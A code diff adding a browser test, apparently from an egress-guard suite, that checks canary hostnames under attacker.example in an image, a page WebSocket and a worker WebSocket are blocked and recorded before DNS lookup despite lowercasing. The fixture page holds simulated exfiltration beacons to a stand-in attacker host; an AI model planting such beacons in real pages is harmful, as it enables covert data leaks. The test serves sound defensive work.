@@ -869,6 +869,60 @@ connection.createOffer().then((offer) => connection.setLocalDescription(offer));
   });
 });
 
+describe('a canary in a host name: the browser writes it in small letters, and it is still caught', () => {
+  test('in a sub-resource, a page socket and a worker socket: refused and recorded before the name is looked up', async () => {
+    // A proxy of its own, whose name lookups are counted. No name resolves, so nothing leaves.
+    const { HostChecker } = await import('./hosts.ts');
+    const looked: string[] = [];
+    const hosts = new HostChecker({
+      allowLocalhost: true,
+      lookup: async (host) => {
+        looked.push(host);
+        throw new Error('no such name');
+      },
+    });
+    const counted = await startEgressProxy({ allowLocalhost: true, hosts });
+    const started = await chromium.launch(egressLaunchOptions(counted));
+    const site = await serve((path) =>
+      path === '/w.js'
+        ? script(`new WebSocket('ws://AP-CANARY-WORKERNAME.attacker.example/x');`)
+        : html(`<!doctype html><title>Names</title><main><h1>Names</h1><a href="/">Home</a>
+<img src="http://AP-CANARY-IMAGENAME1.attacker.example/pixel.png" alt="">
+<script>new Worker('/w.js'); new WebSocket('ws://AP-CANARY-PAGENAME12.attacker.example/x');</script></main>`),
+    );
+    const context = await started.newContext({ serviceWorkers: 'block', acceptDownloads: false });
+    bindEgress(context, counted);
+    try {
+      const page = await context.newPage();
+      const [journey, agent] = journeyFor(`${site.url}/`, [{ click: 'Home' }]);
+      const adapter = createAdapter('scripted');
+      await adapter.start(journey, { page, journey, agent, model: null, runDir: '', allowLocalhost: true });
+      const leaks = async (): Promise<string[]> =>
+        (await adapter.evidence()).findings
+          .filter((finding) => finding.kind === 'canary_leak')
+          .map((finding) => finding.detail)
+          .sort();
+      const deadline = Date.now() + 10_000;
+      while ((await leaks()).length < 3 && Date.now() < deadline) await page.waitForTimeout(100);
+      const found = await leaks();
+      await adapter.stop();
+      expect(found).toEqual(
+        [
+          'A request to a name carrying the canary was blocked before the name was looked up: http://ap-canary-imagename1.attacker.example/pixel.png.',
+          'A request to a name carrying the canary was blocked before the name was looked up: http://ap-canary-pagename12.attacker.example/x.',
+          'A request to a name carrying the canary was blocked before the name was looked up: https://ap-canary-workername.attacker.example:80/.',
+        ].sort(),
+      );
+      expect(looked.filter((name) => /canary/i.test(name))).toEqual([]);
+    } finally {
+      await context.close();
+      await started.close();
+      await counted.close();
+      await site.close();
+    }
+  });
+});
+
 describe('what the guard takes out of every frame, and what the browser is started without', () => {
   // Each is shown against a page the guard is not installed on (or a browser started without the
   // switch), so that the test shows the thing exists and is taken away, not merely that nothing ran.
